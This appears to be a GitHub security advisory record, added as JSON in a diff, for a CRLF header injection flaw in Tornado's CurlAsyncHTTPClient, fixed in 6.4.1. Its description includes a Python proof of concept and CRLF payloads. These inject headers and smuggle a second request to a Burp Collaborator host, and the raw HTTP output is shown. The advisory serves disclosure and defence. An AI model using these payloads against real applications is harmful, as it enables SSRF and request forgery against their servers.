@@ -1,0 +1,136 @@
+{
+  "ghsa_id": "GHSA-w235-7p84-xx57",
+  "cve_id": null,
+  "url": "https://api.github.com/advisories/GHSA-w235-7p84-xx57",
+  "html_url": "https://github.com/advisories/GHSA-w235-7p84-xx57",
+  "summary": "Tornado has a CRLF injection in CurlAsyncHTTPClient headers",
+  "description": "### Summary\nTornado’s `curl_httpclient.CurlAsyncHTTPClient` class is vulnerable to CRLF (carriage return/line feed) injection in the request headers.\n\n### Details\nWhen an HTTP request is sent using `CurlAsyncHTTPClient`, Tornado does not reject carriage return (\\r) or line feed (\\n) characters in the request headers. As a result, if an application includes an attacker-controlled header value in a request sent using `CurlAsyncHTTPClient`, the attacker can inject arbitrary headers into the request or cause the application to send arbitrary requests to the specified server.\n\nThis behavior differs from that of the standard `AsyncHTTPClient` class, which does reject CRLF characters.\n\nThis issue appears to stem from libcurl's (as well as pycurl's) lack of validation for the [`HTTPHEADER`](https://curl.se/libcurl/c/CURLOPT_HTTPHEADER.html) option. libcurl’s documentation states:\n\n> The headers included in the linked list must not be CRLF-terminated, because libcurl adds CRLF after each header item itself. Failure to comply with this might result in strange behavior. libcurl passes on the verbatim strings you give it, without any filter or other safe guards. That includes white space and control characters.\n\npycurl similarly appears to assume that the headers adhere to the correct format. Therefore, without any validation on Tornado’s part, header names and values are included verbatim in the request sent by `CurlAsyncHTTPClient`, including any control characters that have special meaning in HTTP semantics.\n\n### PoC\nThe issue can be reproduced using the following script:\n\n```python\nimport asyncio\n\nfrom tornado import httpclient\nfrom tornado import curl_httpclient\n\nasync def main():\n    http_client = curl_httpclient.CurlAsyncHTTPClient()\n\n    request = httpclient.HTTPRequest(\n        # Burp Collaborator payload\n        \"http://727ymeu841qydmnwlol261ktkkqbe24qt.oastify.com/\",\n        method=\"POST\",\n        body=\"body\",\n        # Injected header using CRLF characters\n        headers={\"Foo\": \"Bar\\r\\nHeader: Injected\"}\n    )\n\n    response = await http_client.fetch(request)\n    print(response.body)\n\n    http_client.close()\n\nif __name__ == \"__main__\":\n    asyncio.run(main())\n```\n\nWhen the specified server receives the request, it contains the injected header (`Header: Injected`) on its own line:\n\n```http\nPOST / HTTP/1.1\nHost: 727ymeu841qydmnwlol261ktkkqbe24qt.oastify.com\nUser-Agent: Mozilla/5.0 (compatible; pycurl)\nAccept: */*\nAccept-Encoding: gzip,deflate\nFoo: Bar\nHeader: Injected\nContent-Length: 4\nContent-Type: application/x-www-form-urlencoded\n\nbody\n```\n\nThe attacker can also construct entirely new requests using a payload with multiple CRLF sequences. For example, specifying a header value of `\\r\\n\\r\\nPOST /attacker-controlled-url HTTP/1.1\\r\\nHost: 727ymeu841qydmnwlol261ktkkqbe24qt.oastify.com` results in the server receiving an additional, attacker-controlled request:\n\n```http\nPOST /attacker-controlled-url HTTP/1.1\nHost: 727ymeu841qydmnwlol261ktkkqbe24qt.oastify.com\nContent-Length: 4\nContent-Type: application/x-www-form-urlencoded\n\nbody\n```\n\n### Impact\nApplications using the Tornado library to send HTTP requests with untrusted header data are affected. This issue may facilitate the exploitation of server-side request forgery (SSRF) vulnerabilities.",
+  "type": "reviewed",
+  "severity": "medium",
+  "repository_advisory_url": "https://api.github.com/repos/tornadoweb/tornado/security-advisories/GHSA-w235-7p84-xx57",
+  "source_code_location": "https://github.com/tornadoweb/tornado",
+  "identifiers": [
+    {
+      "value": "GHSA-w235-7p84-xx57",
+      "type": "GHSA"
+    }
+  ],
+  "references": [
+    "https://github.com/tornadoweb/tornado/security/advisories/GHSA-w235-7p84-xx57",
+    "https://github.com/tornadoweb/tornado/commit/7786f09f84c9f3f2012c4cf3878417cb9f053669",
+    "https://github.com/advisories/GHSA-w235-7p84-xx57"
+  ],
+  "published_at": "2024-06-06T21:46:31Z",
+  "updated_at": "2024-06-07T06:50:03Z",
+  "github_reviewed_at": "2024-06-06T21:46:31Z",
+  "nvd_published_at": null,
+  "withdrawn_at": null,
+  "vulnerabilities": [
+    {
+      "package": {
+        "ecosystem": "pip",
+        "name": "tornado"
+      },
+      "vulnerable_version_range": "<= 6.4.0",
+      "first_patched_version": "6.4.1",
+      "vulnerable_functions": [
+
+      ]
+    }
+  ],
+  "cvss_severities": {
+    "cvss_v3": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N",
+      "score": 6.5
+    },
+    "cvss_v4": {
+      "vector_string": null,
+      "score": 0.0
+    }
+  },
+  "cwes": [
+    {
+      "cwe_id": "CWE-93",
+      "name": "Improper Neutralization of CRLF Sequences"
+    }
+  ],
+  "credits": [
+    {
+      "user": {
+        "login": "sha0sum",
+        "id": 63056677,
+        "node_id": "MDQ6VXNlcjYzMDU2Njc3",
+        "avatar_url": "https://avatars.githubusercontent.com/u/63056677?v=4",
+        "gravatar_id": "",
+        "url": "https://api.github.com/users/sha0sum",
+        "html_url": "https://github.com/sha0sum",
+        "followers_url": "https://api.github.com/users/sha0sum/followers",
+        "following_url": "https://api.github.com/users/sha0sum/following{/other_user}",
+        "gists_url": "https://api.github.com/users/sha0sum/gists{/gist_id}",
+        "starred_url": "https://api.github.com/users/sha0sum/starred{/owner}{/repo}",
+        "subscriptions_url": "https://api.github.com/users/sha0sum/subscriptions",
+        "organizations_url": "https://api.github.com/users/sha0sum/orgs",
+        "repos_url": "https://api.github.com/users/sha0sum/repos",
+        "events_url": "https://api.github.com/users/sha0sum/events{/privacy}",
+        "received_events_url": "https://api.github.com/users/sha0sum/received_events",
+        "type": "User",
+        "user_view_type": "public",
+        "site_admin": false
+      },
+      "type": "reporter"
+    },
+    {
+      "user": {
+        "login": "mschwager",
+        "id": 1724818,
+        "node_id": "MDQ6VXNlcjE3MjQ4MTg=",
+        "avatar_url": "https://avatars.githubusercontent.com/u/1724818?v=4",
+        "gravatar_id": "",
+        "url": "https://api.github.com/users/mschwager",
+        "html_url": "https://github.com/mschwager",
+        "followers_url": "https://api.github.com/users/mschwager/followers",
+        "following_url": "https://api.github.com/users/mschwager/following{/other_user}",
+        "gists_url": "https://api.github.com/users/mschwager/gists{/gist_id}",
+        "starred_url": "https://api.github.com/users/mschwager/starred{/owner}{/repo}",
+        "subscriptions_url": "https://api.github.com/users/mschwager/subscriptions",
+        "organizations_url": "https://api.github.com/users/mschwager/orgs",
+        "repos_url": "https://api.github.com/users/mschwager/repos",
+        "events_url": "https://api.github.com/users/mschwager/events{/privacy}",
+        "received_events_url": "https://api.github.com/users/mschwager/received_events",
+        "type": "User",
+        "user_view_type": "public",
+        "site_admin": false
+      },
+      "type": "reporter"
+    },
+    {
+      "user": {
+        "login": "ahpaleus",
+        "id": 38883201,
+        "node_id": "MDQ6VXNlcjM4ODgzMjAx",
+        "avatar_url": "https://avatars.githubusercontent.com/u/38883201?v=4",
+        "gravatar_id": "",
+        "url": "https://api.github.com/users/ahpaleus",
+        "html_url": "https://github.com/ahpaleus",
+        "followers_url": "https://api.github.com/users/ahpaleus/followers",
+        "following_url": "https://api.github.com/users/ahpaleus/following{/other_user}",
+        "gists_url": "https://api.github.com/users/ahpaleus/gists{/gist_id}",
+        "starred_url": "https://api.github.com/users/ahpaleus/starred{/owner}{/repo}",
+        "subscriptions_url": "https://api.github.com/users/ahpaleus/subscriptions",
+        "organizations_url": "https://api.github.com/users/ahpaleus/orgs",
+        "repos_url": "https://api.github.com/users/ahpaleus/repos",
+        "events_url": "https://api.github.com/users/ahpaleus/events{/privacy}",
+        "received_events_url": "https://api.github.com/users/ahpaleus/received_events",
+        "type": "User",
+        "user_view_type": "public",
+        "site_admin": false
+      },
+      "type": "reporter"
+    }
+  ],
+  "comments": 2,
+  "cvss": {
+    "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N",
+    "score": 6.5
+  }
+}
